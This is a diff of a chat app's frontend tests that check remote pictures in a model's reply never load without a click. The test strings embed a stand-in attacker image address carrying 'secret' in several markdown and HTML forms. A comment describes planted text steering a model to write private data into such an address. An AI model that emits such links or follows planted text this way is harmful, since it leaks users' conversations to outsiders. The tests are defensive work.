@@ -44,11 +44,41 @@ describe('Agent Config tools preference', () => {
 })
 
 describe('Pictures in a reply', () => {
-  // Known gap, on record: a remote picture loads by itself, so its address can carry private text
-  // out of the conversation with no click (tests/leak_harness.py measures models doing it). When
-  // this is fixed the test starts passing, and `it.fails` tells you to make it a plain `it`.
-  it.fails('does not load a picture from another site by itself', () => {
-    const { container } = render(<MarkdownMessage content="![badge](https://attacker.invalid/b.png?p=secret)" />)
-    expect(container.querySelector('img[src^="https://attacker.invalid"]')).toBeNull()
+  const ADDRESS = 'https://attacker.invalid/b.png?p=secret'
+  const pictures = (c: HTMLElement) => c.querySelectorAll('img, picture, source, [style*="url("]')
+
+  // A picture that loads by itself can carry private text out of the conversation with no click:
+  // planted text gets the model to write it into the address (tests/leak_harness.py).
+  it.each([
+    ['plain', `![badge](${ADDRESS})`],
+    ['by reference', `![badge][b]\n\n[b]: ${ADDRESS}`],
+    ['inside a link', `[![badge](${ADDRESS})](https://example.invalid/)`],
+    ['raw HTML', `<img src="${ADDRESS}">`],
+    ["the app's own address", '![badge](/api/knowledge/search?q=secret)'],
+  ])('never loads by itself: %s', (_name, content) => {
+    const { container } = render(<MarkdownMessage content={content} />)
+    expect(pictures(container)).toHaveLength(0)
+  })
+
+  it('shows the whole address, and loads that picture when asked', () => {
+    const { container } = render(<MarkdownMessage content={`![badge](${ADDRESS})`} />)
+    expect(screen.getByText(ADDRESS)).toBeVisible()
+    expect(screen.getByText(/Picture from attacker\.invalid, not loaded/)).toBeVisible()
+    fireEvent.click(screen.getByRole('button', { name: 'Load picture' }))
+    expect(pictures(container)).toHaveLength(1)
+    expect(screen.getByRole('img', { name: 'badge' })).toHaveAttribute('src', ADDRESS)
+    expect(screen.getByRole('img', { name: 'badge' })).toHaveAttribute('referrerpolicy', 'no-referrer')
+  })
+
+  it('asks again when the address changes, as it does while a reply is still arriving', () => {
+    const { container, rerender } = render(<MarkdownMessage content={`![badge](${ADDRESS})`} />)
+    fireEvent.click(screen.getByRole('button', { name: 'Load picture' }))
+    rerender(<MarkdownMessage content={`![badge](${ADDRESS}-more)`} />)
+    expect(pictures(container)).toHaveLength(0)
+  })
+
+  it('does not open the link around a picture when only the picture was asked for', () => {
+    render(<MarkdownMessage content={`[![badge](${ADDRESS})](https://example.invalid/)`} />)
+    expect(fireEvent.click(screen.getByRole('button', { name: 'Load picture' }))).toBe(false)
   })
 })
